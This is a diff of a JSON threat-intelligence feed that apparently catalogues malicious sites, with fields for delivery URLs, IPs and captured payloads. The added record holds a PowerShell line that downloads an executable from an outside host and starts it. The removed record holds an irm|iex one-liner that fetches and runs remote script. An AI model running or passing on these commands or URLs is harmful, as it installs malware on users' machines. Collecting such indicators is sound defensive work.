@@ -1,5 +1,29 @@
 [
   {
+    "UrlDomain": "www.biletfit.com",
+    "DeliveryUrl": [
+      "woodland-furniture.com"
+    ],
+    "PayloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "IP": [
+      "94.199.206.112"
+    ],
+    "Related": [
+      {
+        "Value": "iture.com",
+        "Type": "Discovered"
+      }
+    ],
+    "Payload": "$p=\"$env:APPDATA\\uni2\\Beautifull.exe\"; New-Item (Split-Path $p) -ItemType Directory -Force | Out-Null; curl.exe -fsL -o \"$p\" \"https://woodland-furniture[.]com\"; if (Test-Path $p) { Start-Process $p }; exit",
+    "ResolvedDownloadUrl": [
+      "https://woodland-furniture.com"
+    ],
+    "ReportId": "cmx7oxco30ejq0omle7mq08wh",
+    "ScannedAt": "2026-12-03T15:09:17.107000+00:00"
+  },
+  {
     "UrlDomain": "www.sternenwind.info",
     "DeliveryUrl": [],
     "PayloadUrl": [
@@ -9424,24 +9448,5 @@
     ],
     "ReportId": "cmwzd6ocn0ith0omltr54b6zu",
     "ScannedAt": "2026-11-27T19:18:27.332000+00:00"
-  },
-  {
-    "UrlDomain": "aispar.africa",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/122c9ed39540c827"
-    ],
-    "IP": [
-      "102.212.247.147"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/122c9ed39540c827')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/122c9ed39540c827"
-    ],
-    "ReportId": "cmwz4gsnv0iq30omlwd650f6z",
-    "ScannedAt": "2026-11-27T15:14:22.926000+00:00"
   }
 ]
